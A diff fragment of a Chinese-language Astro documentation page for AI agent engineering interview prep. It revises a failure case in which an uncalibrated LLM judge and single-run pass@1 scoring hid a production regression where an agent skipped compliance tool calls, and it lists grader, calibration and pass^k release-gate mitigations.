-  blastRadius="团队失去对发布质量的客观感知，形成「越调 Prompt 离线分越高、线上工单越炸」的负向飞轮，严重削弱业务方对 Agent 自动化的信任。"
-  mitigation="1）建立分层 Grader 金字塔：能用确定性代码验证的（工具调用序列、参数 Schema、数据库终态、合规红线正则）绝不交给 LLM Judge；2）对必须使用 LLM Judge 的开放维度实施持续人工校准（与专家盲评对齐 Cohen's Kappa >= 0.80），使用二值拆分 Rubric、Swap 位置互换去偏与 McNemar/Bootstrap 显著性检验；3）核心生产任务以 pass^k（如 pass^5）替代单次 pass@1 作为上线硬门禁。"
+  symptom="一次 Prompt 优化与模型小版本升级离线跑出 92% 高分顺利全量，48 小时后人工质检与客诉飙升：复杂多轮场景频频漏调核验工具、违背合规口径，真实连续稳定性跌破 55%。"
+  rootCause="离线评测三重缺陷：① 只看单次 pass@1 掩盖随机抖动；② 只评最终文本不评工具调用轨迹（Trajectory）与真实环境终态；③ 直接用未经人工校准的 LLM Judge，其冗长/语气偏置给更长更礼貌的新回复打出高分，掩盖了跳过关键风控工具调用的严重回归。"
+  blastRadius="团队丧失对发布质量的客观感知，陷入「离线分越高、线上客诉越炸」的负向飞轮。"
+  mitigation="1）分层 Grader 金字塔：能用代码验证的（工具序列、参数 Schema、数据库终态、合规正则）绝不交给 LLM Judge；2）开放维度 Judge 持续与专家盲评校准（Cohen's Kappa >= 0.80），采用二值 Rubric、Swap 位置互换去偏与 McNemar/Bootstrap 显著性检验；3）核心生产任务改用 pass^k（如 pass^5）替代单次 pass@1 作发布硬门禁。"
   detectionMetric="judge_vs_human_kappa < 0.80 | critical_policy_pass_pow_5 < 0.80 | trajectory_tool_omission_rate 环比上升 > 2%"
   relatedLinks={[
     { label: 'Agent 评测体系与 pass^k', href: '/knowledge/05-eval-posttraining/agent-evaluation/' },
@@ -247,7 +265,7 @@ import FailureAnatomy from '@components/FailureAnatomy.astro';
   ]}
 />
 
-## 三、面试中如何把故障原型讲出 Staff 级深度
+## 四、面试排障复盘 4 步骨架
 
 <Callout type="must-know" title="排障与复盘回答的 4 步骨架：信号 → 定界 → 止血 → 架构免疫">
 在故障排查或行为面追问「你处理过最棘手的 Agent 生产问题是什么」时，不要停留在「我们改了 Prompt 就好了」。高质量工程回答必须依次落地四个动作：
